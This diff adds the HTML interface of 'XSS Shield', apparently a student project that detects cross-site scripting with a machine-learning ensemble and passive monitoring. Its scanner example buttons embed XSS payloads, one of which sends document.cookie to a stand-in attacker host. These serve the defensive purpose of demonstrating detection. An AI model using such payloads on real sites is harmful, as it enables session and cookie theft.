@@ -1,0 +1,349 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="light dark">
+<title>XSS Shield</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500&family=IBM+Plex+Sans:wght@400;500;600&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="styles.css">
+</head>
+<body>
+
+<header class="topbar">
+  <div class="wrap topbar-inner">
+    <a class="wordmark" href="#scanner"><span class="logo" aria-hidden="true"></span>XSS Shield</a>
+    <nav class="nav" aria-label="Main">
+      <a href="#scanner"  data-page="scanner">Scanner</a>
+      <a href="#overview" data-page="overview">Overview</a>
+      <a href="#monitor"  data-page="monitor">Passive monitor</a>
+      <a href="#watch"    data-page="watch">Attacker watch</a>
+      <a href="#models"   data-page="models">Models</a>
+      <a href="#attacks"  data-page="attacks">XSS attacks</a>
+    </nav>
+    <span class="api-status" id="api-status" title="Connection to the XSS Shield server">Connecting…</span>
+  </div>
+</header>
+
+<main>
+
+<!-- SCANNER -->
+<section class="page" id="page-scanner">
+  <div class="wrap">
+    <div class="intro">
+      <h1>Check a website for XSS attacks</h1>
+      <p class="lede">Paste a page address. XSS Shield visits the page once, like any visitor, decodes any hidden code and tells you whether the link or the page contains an XSS attack. No attack or test input is ever sent: code in the link is judged from the address and left out of the visit.</p>
+    </div>
+
+    <form class="scanbar" id="scan-form" novalidate>
+      <label class="sr-only" for="url-input">Website address</label>
+      <input id="url-input" type="url" inputmode="url" autocomplete="off" spellcheck="false"
+             placeholder="https://example.com/?q=shoes">
+      <button type="submit" id="scan-btn">Check website</button>
+    </form>
+    <p class="form-error" id="form-error" role="alert" hidden></p>
+
+    <div class="examples">
+      <span>Try an example (the attack part is never sent):</span>
+      <button type="button" class="chip-btn" data-action="example" data-url="https://example.com/?q=<script>fetch('//attacker.example/?c='+document.cookie)</script>">Reflected</button>
+      <button type="button" class="chip-btn" data-action="example" data-url="https://example.com/?q=%3Cimg%20src%3Dx%20onerror%3Dalert(document.domain)%3E">Encoded</button>
+      <button type="button" class="chip-btn" data-action="example" data-url="https://example.com/#<svg onload=alert(1)>">DOM-based</button>
+      <button type="button" class="chip-btn" data-action="example" data-url="https://www.wikipedia.org/">Normal page</button>
+    </div>
+
+    <ol class="progress" id="progress" hidden>
+      <li><span class="mark"></span><div><strong>Opening the page</strong><span>One normal visit; any code in the link stays out of the request</span></div></li>
+      <li><span class="mark"></span><div><strong>Decoding hidden code</strong><span>Reversing URL, HTML-entity, JavaScript, CSS, UTF-7, Base64 and char-code encoding, however many layers deep</span></div></li>
+      <li><span class="mark"></span><div><strong>Reading 55 features</strong><span>Tags, event handlers, JavaScript behaviour and how the code was hidden</span></div></li>
+      <li><span class="mark"></span><div><strong>Running the models</strong><span>Four classifiers combined by a stacking ensemble</span></div></li>
+      <li><span class="mark"></span><div><strong>Scoring the risk</strong><span>Rating each finding and preparing fixes</span></div></li>
+    </ol>
+
+    <article class="report" id="report" hidden></article>
+  </div>
+</section>
+
+<!-- OVERVIEW -->
+<section class="page" id="page-overview" hidden>
+  <div class="wrap">
+    <div class="intro">
+      <h1>Overview</h1>
+      <p class="lede">Everything XSS Shield is doing on this computer: the model in use, your scans, your monitored websites, attackers on your sites and what the model is learning.</p>
+    </div>
+    <div class="cards" id="ov-cards"></div>
+    <dl class="stats">
+      <div><dt>Websites checked</dt><dd id="st-total">0</dd></div>
+      <div><dt>Attacks found</dt><dd id="st-attacks">0</dd></div>
+      <div><dt>Critical</dt><dd id="st-critical">0</dd></div>
+      <div><dt>Clean</dt><dd id="st-clean">0</dd></div>
+    </dl>
+    <div class="block-head row">
+      <h2>Scan history</h2>
+    </div>
+    <div class="table-scroll"><table class="data">
+      <thead><tr><th scope="col">Time</th><th scope="col">Website</th><th scope="col">Result</th><th scope="col">Risk</th></tr></thead>
+      <tbody id="log-body"></tbody>
+    </table></div>
+  </div>
+</section>
+
+<!-- PASSIVE MONITOR -->
+<section class="page" id="page-monitor" hidden>
+  <div class="wrap">
+    <div class="intro">
+      <h1>Passive monitor</h1>
+      <p class="lede">Visits websites like a normal visitor, without sending any attack, and grades how well each one is protected. Your websites are checked on an adaptive schedule; the Tranco list adds India's top sites. Real risks become draft reports for the site owner or CERT-In.</p>
+    </div>
+    <div class="toolbar">
+      <span id="mon-status" class="status-text">Loading…</span>
+      <span class="toolbar-actions">
+        <button type="button" class="btn ghost" data-action="run-mine">Run now on your websites</button>
+        <button type="button" class="btn ghost" data-action="run-all">Run on the full site list</button>
+        <button type="button" class="btn ghost" data-action="tranco">Download the Tranco list</button>
+      </span>
+    </div>
+    <section class="block">
+      <div class="block-head"><h2>Your websites</h2><p>Added websites are checked right away and then on the adaptive schedule (24 h, 6 h for weak sites). Normal visits only: no test input is sent.</p></div>
+      <form class="site-form" id="mon-add-form">
+        <label class="sr-only" for="mon-add-url">Website address</label>
+        <input id="mon-add-url" type="url" placeholder="https://your-website.com/" required>
+        <button type="submit" class="btn">Add and check</button>
+      </form>
+      <p class="form-error" id="mon-add-error" role="alert" hidden></p>
+      <ul class="plain-list" id="mon-mine"><li class="empty">No websites added yet.</li></ul>
+    </section>
+    <section class="block">
+      <div class="block-head"><h2>Protection grades</h2><p>A = well protected, F = poorly protected. Changes are compared with the previous run.</p></div>
+      <div class="table-scroll"><table class="data">
+        <thead><tr><th scope="col">Website</th><th scope="col">Grade</th><th scope="col">Failed checks</th><th scope="col">Risky scripts</th><th scope="col">Changes since last run</th></tr></thead>
+        <tbody id="mon-body"><tr><td colspan="5" class="empty">No run yet.</td></tr></tbody>
+      </table></div>
+      <button type="button" class="link-btn show-all" data-action="mon-more" id="mon-more" hidden></button>
+    </section>
+    <section class="block">
+      <div class="block-head"><h2>Disclosures</h2><p>Nothing is sent until you approve it. Approved reports are written to logs/outbox/ for you to send. A report is marked Fixed automatically when the next run no longer finds the issue.</p></div>
+      <div class="table-scroll"><table class="data">
+        <thead><tr><th scope="col">Website</th><th scope="col">Issues</th><th scope="col">Contact</th><th scope="col">Status</th><th scope="col"></th></tr></thead>
+        <tbody id="disc-body"><tr><td colspan="5" class="empty">No reports yet.</td></tr></tbody>
+      </table></div>
+    </section>
+  </div>
+</section>
+
+<!-- ATTACKER WATCH -->
+<section class="page" id="page-watch" hidden>
+  <div class="wrap">
+    <div class="intro">
+      <h1>Attacker watch</h1>
+      <p class="lede">Reads your own website's access log and spots visitors who are scouting and testing it, before the real attack. Rules decide the stage; a behaviour model (Isolation Forest) also flags unusual sessions.</p>
+    </div>
+    <div class="toolbar">
+      <label for="watch-site">Website</label>
+      <select id="watch-site"></select>
+      <span id="watch-status" class="status-text">Loading…</span>
+    </div>
+    <section class="block">
+      <div class="block-head"><h2>Your access logs</h2><p>Give the full path of a log file on this computer, in Apache/Nginx "combined" or "common" format. New lines are read every few seconds; after a restart reading continues where it stopped.</p></div>
+      <form class="site-form" id="src-form">
+        <label class="sr-only" for="src-site">Website address</label>
+        <input id="src-site" type="url" placeholder="https://your-website.com/" required>
+        <label class="sr-only" for="src-path">Log file path</label>
+        <input id="src-path" type="text" placeholder="C:\nginx\logs\access.log" required>
+        <button type="submit" class="btn">Follow this log</button>
+      </form>
+      <form class="site-form" id="upload-form">
+        <label class="sr-only" for="upload-site">Website address</label>
+        <input id="upload-site" type="url" placeholder="https://your-website.com/" required>
+        <label class="sr-only" for="upload-file">Log file</label>
+        <input id="upload-file" type="file" accept=".log,.txt,text/plain" required>
+        <button type="submit" class="btn">Upload log file</button>
+      </form>
+      <p class="form-error" id="src-error" role="alert" hidden></p>
+      <div class="table-scroll"><table class="data">
+        <thead><tr><th scope="col">Website</th><th scope="col">Log file</th><th scope="col">Added</th><th scope="col"></th></tr></thead>
+        <tbody id="src-body"><tr><td colspan="4" class="empty">No log files registered yet.</td></tr></tbody>
+      </table></div>
+    </section>
+    <section class="block">
+      <div class="block-head"><h2>Visitors</h2><p>Normal → Scouting → Testing → Attacking</p></div>
+      <div class="table-scroll"><table class="data">
+        <thead><tr><th scope="col">Visitor</th><th scope="col">Stage</th><th scope="col">Likely attack point</th><th scope="col">Evidence</th></tr></thead>
+        <tbody id="watch-visitors"><tr><td colspan="4" class="empty">No visitors yet.</td></tr></tbody>
+      </table></div>
+    </section>
+    <section class="block">
+      <div class="block-head"><h2>Incidents</h2><p>Stored in the database with their evidence. The evidence score adds up the weights of the evidence; it is not a probability. Visitors are shown as salted hashes, never as IP addresses.</p></div>
+      <div class="table-scroll"><table class="data">
+        <thead><tr><th scope="col">Visitor</th><th scope="col">Type</th><th scope="col">Severity</th><th scope="col">Evidence score</th><th scope="col">Status</th><th scope="col">Summary</th></tr></thead>
+        <tbody id="watch-incidents"><tr><td colspan="6" class="empty">No incidents yet.</td></tr></tbody>
+      </table></div>
+    </section>
+    <section class="block">
+      <div class="block-head"><h2>Alerts</h2><p>Raised every time a visitor moves to a higher stage.</p></div>
+      <ol class="timeline compact" id="watch-alerts"><li class="empty">No alerts yet.</li></ol>
+    </section>
+  </div>
+</section>
+
+<!-- MODELS -->
+<section class="page" id="page-models" hidden>
+  <div class="wrap">
+    <div class="intro">
+      <h1>Models</h1>
+      <p class="lede">The models XSS Shield is using right now, with their measured results. Every number on this page is read from the deployed model files and recomputed when they change.</p>
+    </div>
+    <div class="cards" id="md-cards"><div class="card skeleton"></div><div class="card skeleton"></div><div class="card skeleton"></div><div class="card skeleton"></div></div>
+
+    <section class="block">
+      <div class="block-head"><h2>All models compared</h2><p id="md-compare-note">Every model trained on the same data and tested on the same held-out samples (near-copies never cross the split). Precision: how many flagged items really were attacks. Recall: how many attacks were caught.</p></div>
+      <div class="table-scroll"><table class="data num">
+        <thead><tr><th scope="col">Model</th><th scope="col">Accuracy</th><th scope="col">Precision</th><th scope="col">Recall</th><th scope="col">F1 score</th><th scope="col">False alarms</th><th scope="col">Missed attacks</th></tr></thead>
+        <tbody id="md-compare"><tr><td colspan="7" class="empty">Loading…</td></tr></tbody>
+      </table></div>
+    </section>
+
+    <div class="two-col">
+      <section class="block">
+        <div class="block-head"><h2>Robustness of the deployed model</h2><p>Harder tests than the plain test set.</p></div>
+        <div class="table-scroll"><table class="data num">
+          <thead><tr><th scope="col">Test</th><th scope="col">Result</th><th scope="col">Samples</th></tr></thead>
+          <tbody id="md-robust"><tr><td colspan="3" class="empty">Loading…</td></tr></tbody>
+        </table></div>
+      </section>
+      <section class="block">
+        <div class="block-head"><h2>Attacker Watch behaviour model</h2><p id="md-behaviour-note">Isolation Forest, evaluated on simulated test traffic it never saw.</p></div>
+        <div class="table-scroll"><table class="data num">
+          <thead><tr><th scope="col">Traffic</th><th scope="col">Flagged</th><th scope="col">Requests until flagged</th></tr></thead>
+          <tbody id="md-behaviour"><tr><td colspan="3" class="empty">Loading…</td></tr></tbody>
+        </table></div>
+      </section>
+    </div>
+
+    <section class="block">
+      <div class="block-head"><h2>On real websites</h2><p id="md-real-note">How the model judges real pages and real links, instead of test cases.</p></div>
+      <div class="table-scroll"><table class="data num">
+        <thead><tr><th scope="col">Measure</th><th scope="col">Result</th><th scope="col">Count</th></tr></thead>
+        <tbody id="md-real"><tr><td colspan="3" class="empty">Loading…</td></tr></tbody>
+      </table></div>
+    </section>
+
+    <section class="block">
+      <div class="block-head"><h2>Training data</h2><p>Split 80/20 by group: near-identical samples always land on the same side, so no copy of a test sample is trained on.</p></div>
+      <div class="table-scroll"><table class="data num">
+        <thead><tr><th scope="col">Source</th><th scope="col">Attacks</th><th scope="col">Safe</th></tr></thead>
+        <tbody id="md-dataset"><tr><td colspan="3" class="empty">Loading…</td></tr></tbody>
+      </table></div>
+    </section>
+
+    <section class="block">
+      <div class="block-head"><h2>Self-learning</h2><p id="learn-status">Teach the model an example it got wrong. A new model is only promoted if it still reaches 90% on attacks AND on normal code in the independent validation set; otherwise the old one is kept.</p></div>
+      <form class="learn-form" id="learn-form">
+        <label for="learn-text">Teach the model an example</label>
+        <textarea id="learn-text" rows="2" maxlength="5000" spellcheck="false" placeholder="&lt;svg onload=alert(1)&gt;" required></textarea>
+        <div class="learn-row">
+          <select id="learn-label" aria-label="Label"><option value="1">This is an attack</option><option value="0">This is safe code</option></select>
+          <label class="check"><input type="checkbox" id="learn-validation"> Add to the validation set instead (never trained on)</label>
+          <button type="submit" class="btn">Submit</button>
+        </div>
+      </form>
+      <p class="form-error" id="learn-error" role="alert" hidden></p>
+      <div id="learn-conflicts-box" hidden>
+        <h3 class="sub">Conflicting labels</h3>
+        <div class="table-scroll"><table class="data">
+          <thead><tr><th scope="col">Sample</th><th scope="col">Labels seen</th><th scope="col">Decide</th></tr></thead>
+          <tbody id="learn-conflicts"><tr><td colspan="3" class="empty">No conflicts.</td></tr></tbody>
+        </table></div>
+      </div>
+    </section>
+
+    <section class="block">
+      <div class="block-head"><h2>About XSS Shield</h2><p>Active and passive detection of cross-site scripting with a decode-aware stacking ensemble. Major project, CMR College of Engineering &amp; Technology.</p></div>
+      <div class="about-grid">
+        <dl class="info-card"><div class="kv"><dt>Detection</dt><dd>Decoder → 55 features → stacking ensemble</dd></div>
+          <div class="kv"><dt>Base classifiers</dt><dd>Random Forest, Extra Trees, XGBoost, SGD</dd></div>
+          <div class="kv"><dt>Meta-learner</dt><dd>Logistic Regression</dd></div>
+          <div class="kv"><dt>Scanning</dt><dd>One normal visit, no attack sent</dd></div></dl>
+        <dl class="info-card"><div class="kv"><dt>Backend</dt><dd>Python, Flask, SQLite</dd></div>
+          <div class="kv"><dt>Machine learning</dt><dd>scikit-learn, XGBoost, pandas</dd></div>
+          <div class="kv"><dt>Frontend</dt><dd>HTML, CSS, JavaScript</dd></div>
+          <div class="kv"><dt>Threat data</dt><dd>CISA KEV, NIST NVD, FIRST EPSS</dd></div></dl>
+      </div>
+    </section>
+  </div>
+</section>
+
+<!-- XSS ATTACKS -->
+<section class="page" id="page-attacks" hidden>
+  <div class="wrap">
+    <div class="intro">
+      <h1>XSS attacks in the real world</h1>
+      <p class="lede">Only the XSS flaws that matter: the ones attackers are using right now, and new ones most likely to be attacked next. Updated every day from official security sources.</p>
+    </div>
+
+    <div class="toolbar">
+      <span id="feed-updated" class="status-text">Loading the latest data…</span>
+      <span class="toolbar-actions"><button type="button" class="btn ghost" data-action="feed-refresh">Refresh now</button></span>
+    </div>
+    <p class="feed-warning" id="feed-warning" hidden></p>
+
+    <dl class="stats" id="feed-stats">
+      <div><dt>Confirmed exploited</dt><dd id="fs-kev">–</dd></div>
+      <div><dt>Added in the last 12 months</dt><dd id="fs-year">–</dd></div>
+      <div><dt>New flaws worth watching</dt><dd id="fs-watch">–</dd></div>
+      <div><dt>New XSS flaws checked (30 days)</dt><dd id="fs-scanned">–</dd></div>
+    </dl>
+
+    <div class="feed-search">
+      <label for="feed-filter">Do you use any of this software?</label>
+      <input id="feed-filter" type="search" autocomplete="off" placeholder="Search a product or CVE, e.g. Zimbra, Exchange, WordPress">
+    </div>
+
+    <section class="block">
+      <div class="block-head">
+        <h2>Under attack right now</h2>
+        <p>XSS flaws the US Cybersecurity and Infrastructure Security Agency has confirmed attackers are using. If you use this software, update it. Source: <a href="https://www.cisa.gov/known-exploited-vulnerabilities-catalog" target="_blank" rel="noopener">CISA Known Exploited Vulnerabilities</a>.</p>
+      </div>
+      <div class="table-scroll"><table class="data">
+        <thead><tr><th scope="col">Confirmed</th><th scope="col">Software</th><th scope="col">What attackers can do</th><th scope="col">Chance of attack</th><th scope="col">CVE</th></tr></thead>
+        <tbody id="kev-body"><tr><td colspan="5" class="empty">Loading…</td></tr></tbody>
+      </table></div>
+      <button type="button" class="link-btn show-all" data-action="kev-more" id="kev-more" hidden></button>
+    </section>
+
+    <section class="block">
+      <div class="block-head">
+        <h2>Likely to be attacked next</h2>
+        <p>New XSS flaws from the last 30 days that are serious (severity 7.0 or higher) or in the top 10% most likely to be exploited. Minor bugs are left out. Sources: <a href="https://nvd.nist.gov/" target="_blank" rel="noopener">NIST NVD</a> and <a href="https://www.first.org/epss/" target="_blank" rel="noopener">FIRST EPSS</a>.</p>
+      </div>
+      <div class="table-scroll"><table class="data">
+        <thead><tr><th scope="col">Published</th><th scope="col">CVE</th><th scope="col">Software</th><th scope="col">Why it's listed</th><th scope="col">Description</th></tr></thead>
+        <tbody id="watch-body"><tr><td colspan="5" class="empty">Loading…</td></tr></tbody>
+      </table></div>
+    </section>
+
+    <section class="block">
+      <div class="block-head">
+        <h2>Notable attacks</h2>
+        <p>Well-documented cases showing who was hit, what happened, and why the attack worked.</p>
+      </div>
+      <ol class="timeline" id="timeline"></ol>
+    </section>
+
+    <section class="block method">
+      <h2>How this page is built</h2>
+      <p>Every entry comes from an official record and links to it. "Chance of attack" is the EPSS score: the probability, recalculated daily by FIRST, that a flaw will be exploited in the next 30 days. Rejected CVEs are never shown. If a source can't be reached, the page keeps the last real copy and shows its date instead of guessing.</p>
+    </section>
+  </div>
+</section>
+
+</main>
+
+<footer class="footer"><div class="wrap">XSS Shield — Major Project, CMR College of Engineering &amp; Technology</div></footer>
+<div class="toasts" id="toasts" aria-live="polite"></div>
+
+<script src="incidents.js"></script>
+<script src="app.js"></script>
+</body>
+</html>
